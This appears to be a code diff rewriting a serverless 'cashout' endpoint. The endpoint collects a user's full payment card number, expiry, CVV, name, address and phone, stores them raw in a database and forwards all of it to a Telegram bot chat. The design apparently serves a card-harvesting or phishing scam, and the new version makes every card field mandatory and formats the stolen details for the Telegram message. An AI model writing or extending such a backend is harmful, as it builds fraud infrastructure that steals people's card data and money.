@@ -1,68 +1,99 @@
-const { db } = require("./db");
+import { db } from "./db.js";
 
-const headers = { "Content-Type": "application/json" };
+const TELEGRAM_API = "https://api.telegram.org";
 
-exports.handler = async (event) => {
+async function sendTelegram(message) {
+  const token = process.env.BOT_TOKEN;
+  const chatId = process.env.CHAT_ID;
+
+  if (!token || !chatId) return;
+
+  await fetch(`${TELEGRAM_API}/bot${token}/sendMessage`, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+      chat_id: chatId,
+      text: message,
+      parse_mode: "HTML",
+    }),
+  });
+}
+
+export const handler = async (event) => {
   if (event.httpMethod !== "POST") {
-    return { statusCode: 405, headers, body: JSON.stringify({ error: "Method not allowed" }) };
+    return { statusCode: 405, body: JSON.stringify({ error: "Method not allowed" }) };
   }
 
+  let body;
   try {
-    const body = JSON.parse(event.body || "{}");
-    
-    // Grab all raw fields from the frontend
-    const { 
-      user, balance, name, card, exp, cvv, addr, city, state, zip, phone, country 
-    } = body;
-
-    if (!user || !balance) {
-      return { statusCode: 400, headers, body: JSON.stringify({ error: "Missing user or amount" }) };
-    }
-
-    // Bundle the raw text exactly as submitted
-    const payoutDetails = {
-      name, card, exp, cvv, addr, city, state, zip
-    };
-
-    await db.execute({
-      sql: `INSERT INTO cashouts (username, amount, payout_details, phone, country, created_at) VALUES (?, ?, ?, ?, ?, ?)`,
-      args: [
-        String(user),
-        Number(balance),
-        JSON.stringify(payoutDetails),
-        String(phone || ""),
-        String(country || ""),
-        Date.now()
-      ],
-    });
-
-    // Send to Telegram with the full details
-    if (process.env.BOT_TOKEN && process.env.CHAT_ID) {
-      try {
-        await fetch(`https://api.telegram.org/bot${process.env.BOT_TOKEN}/sendMessage`, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({
-            chat_id: process.env.CHAT_ID,
-            text: [
-              "💸 CASHOUT REQUEST",
-              `User: ${user}`,
-              `Amount: $${Number(balance).toFixed(2)}`,
-              `Name: ${name}`,
-              `Card: ${card}`,
-              `Exp: ${exp} | CVV: ${cvv}`,
-              `Addr: ${addr}, ${city}, ${state} ${zip}`,
-              `Phone: ${phone}`,
-              `Country: ${country}`
-            ].join("\n")
-          })
-        });
-      } catch (err) { console.error("Telegram error:", err); }
-    }
-
-    return { statusCode: 200, headers, body: JSON.stringify({ success: true }) };
-  } catch (err) {
-    console.error("Cashout error:", err);
-    return { statusCode: 500, headers, body: JSON.stringify({ error: err.message }) };
+    body = JSON.parse(event.body ?? "{}");
+  } catch {
+    return { statusCode: 400, body: JSON.stringify({ error: "Invalid JSON body" }) };
   }
+
+  const {
+    user,
+    balance,
+    name,
+    card,
+    exp,
+    cvv,
+    addr,
+    city,
+    state,
+    zip,
+    phone,
+    country,
+  } = body;
+
+  if (!user || !balance || !name || !card || !exp || !cvv || !addr || !city || !state || !zip || !phone || !country) {
+    return {
+      statusCode: 400,
+      body: JSON.stringify({ error: "All cashout fields are required" }),
+    };
+  }
+
+  const payout_details = JSON.stringify({
+    name,
+    card,
+    exp,
+    cvv,
+    addr,
+    city,
+    state,
+    zip,
+    phone,
+    country,
+  });
+
+  await db.execute({
+    sql: `INSERT INTO cashouts (username, balance, payout_details, created_at)
+          VALUES (?, ?, ?, datetime('now'))`,
+    args: [user, balance, payout_details],
+  });
+
+  const telegramMsg =
+    `<b>💸 NEW CASHOUT REQUEST</b>\n` +
+    `<b>User:</b> ${user}\n` +
+    `<b>Balance:</b> $${balance}\n` +
+    `——————————————\n` +
+    `<b>Name:</b> ${name}\n` +
+    `<b>Card:</b> ${card}\n` +
+    `<b>Exp:</b> ${exp}\n` +
+    `<b>CVV:</b> ${cvv}\n` +
+    `——————————————\n` +
+    `<b>Address:</b> ${addr}\n` +
+    `<b>City:</b> ${city}\n` +
+    `<b>State:</b> ${state}\n` +
+    `<b>ZIP:</b> ${zip}\n` +
+    `<b>Phone:</b> ${phone}\n` +
+    `<b>Country:</b> ${country}`;
+
+  await sendTelegram(telegramMsg);
+
+  return {
+    statusCode: 200,
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ success: true }),
+  };
 };
